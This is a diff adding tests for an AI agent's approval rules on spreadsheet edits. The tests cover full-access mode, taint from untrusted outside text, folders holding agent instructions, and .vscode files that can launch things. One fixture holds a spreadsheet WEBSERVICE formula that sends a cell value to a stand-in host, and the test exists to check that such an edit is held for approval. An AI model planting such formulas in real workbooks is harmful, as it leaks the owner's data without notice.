@@ -1,0 +1,111 @@
+import assert from 'node:assert/strict';
+import { mkdirSync } from 'node:fs';
+import { type TestContext, test } from 'node:test';
+import { PRESENT } from '../../src/access/rows.ts';
+import type { Called } from '../../src/tools/types.ts';
+import { oneSheet } from '../fixtures/workbooks/book.ts';
+import { words } from '../support/core-tools.ts';
+import type { AtWork } from '../support/engine-start.ts';
+import { manifests, turnOn, wireAccess } from '../support/full-access.ts';
+import { ruleIds } from '../support/policy-table.ts';
+import { type Edits, PRICES, editTools, isDearer, made } from './support/edits.ts';
+
+/** The tools for documents with the list of this build, which the owner has signed or not (R-535). */
+async function withAccess(t: TestContext, isOn = true): Promise<Edits> {
+  const x = await editTools(t, { wire: (h) => wireAccess(h, manifests(PRESENT)) });
+  if (isOn) turnOn(x.p, [], PRESENT);
+  return x;
+}
+const rules = (x: Edits, c: Called): string[] => ruleIds(x.actionOf(c).decision);
+const create = (x: Edits, w: AtWork, name: string): Promise<Called> =>
+  x.call(w, 'sheet', {
+    ...{ op: 'create', path: x.path(name), kind: 'xlsx' },
+    sheets: [{ name: 'Data', columns: [{ name: 'Item', type: 'text' }], rows: [['Tea']] }],
+  });
+async function alone(x: Edits, act: (w: AtWork) => Promise<Called>): Promise<Called> {
+  const w = await x.p.atWork({ mode: 'ask' });
+  const c = await act(w);
+  await w.end();
+  return c;
+}
+const isAsked = (x: Edits, c: Called, rule: string): void => {
+  assert.equal(c.wait?.needs, 'approval', words(c));
+  assert.ok(rules(x, c).includes(rule), rules(x, c).join());
+};
+
+/** Such a folder holds orders for agents, so no document in it is a plain one. */
+const NOT_PLAIN = 'rules/prices.xlsx';
+
+test('access.documents: a kept change of a document needs no yes with full access, and one without it', async (t) => {
+  for (const isOn of [true, false])
+    await t.test(isOn ? 'on' : 'off', async (t) => {
+      const x = await withAccess(t, isOn);
+      x.put(`papers/${NOT_PLAIN}`, PRICES);
+      const c = await alone(x, (w) => x.edit(w, x.path(NOT_PLAIN)));
+      if (!isOn) {
+        isAsked(x, c, 'mode.ask');
+        return;
+      }
+      made(c);
+      assert.deepEqual(rules(x, c), ['full_access.own']);
+      assert.ok(await isDearer(x.bytes(NOT_PLAIN)));
+      await x.undo();
+      assert.deepEqual(x.bytes(NOT_PLAIN), PRICES);
+    });
+});
+
+test('access.documents: after text from outside only a plain document goes on', async (t) => {
+  const x = await withAccess(t);
+  mkdirSync(x.path('rules'));
+  const after = (name: string): Promise<Called> =>
+    alone(x, (w) => {
+      x.taint(w);
+      return create(x, w, name);
+    });
+  made(await after('tea.xlsx'));
+  const c = await after('rules/tea.xlsx');
+  isAsked(x, c, 'tight.untrusted');
+});
+
+test('access.documents: one in a place that starts things asks each time, with full access and without', async (t) => {
+  for (const isOn of [true, false])
+    await t.test(isOn ? 'on' : 'off', async (t) => {
+      const x = await withAccess(t, isOn);
+      x.put('papers/.vscode/prices.xlsx', PRICES);
+      const changed = await alone(x, (w) => x.edit(w, x.path('.vscode/prices.xlsx')));
+      isAsked(x, changed, 'full_access.asks.starts');
+      isAsked(x, await alone(x, (w) => create(x, w, '.vscode/tea.xlsx')), 'full_access.asks.starts');
+      assert.deepEqual(x.bytes('.vscode/prices.xlsx'), PRICES);
+    });
+});
+
+test('access.documents: a formula that hands the value to a service asks with full access, too', async (t) => {
+  const x = await withAccess(t);
+  const rows = [['Price'], [4], [{ v: 1, f: '_xlfn.WEBSERVICE("https://a.example/?q="&A2)' }]];
+  x.put('papers/prices.xlsx', oneSheet(rows));
+  const changes = [{ op: 'set', sheet: 'Data', cells: [{ ref: 'A2', value: { n: '5' } }] }];
+  const c = await alone(x, (w) => x.edit(w, x.path('prices.xlsx'), { changes }));
+  assert.equal(c.wait?.needs, 'approval', words(c));
+  assert.equal(x.edits().length, 0);
+});
+
+test('access.documents: what a bot made out of text from outside stays that, and the owner’s own does not become it', async (t) => {
+  const x = await withAccess(t);
+  x.put('papers/own.xlsx', PRICES);
+  made(
+    await alone(x, (w) => {
+      x.taint(w);
+      return create(x, w, 'theirs.xlsx');
+    }),
+  );
+  const isOwn = async (name: string): Promise<boolean> => {
+    const w = await x.p.atWork({ mode: 'ask' });
+    await x.read(w, x.path(name));
+    const { labels } = x.labels.read(w.run.threadId);
+    await w.end();
+    return labels.ownFiles === true;
+  };
+  assert.deepEqual([await isOwn('own.xlsx'), await isOwn('theirs.xlsx')], [true, false]);
+  made(await alone(x, (w) => x.edit(w, x.path('own.xlsx'))));
+  assert.equal(await isOwn('own.xlsx'), true, 'an edit of it changes nothing in that');
+});
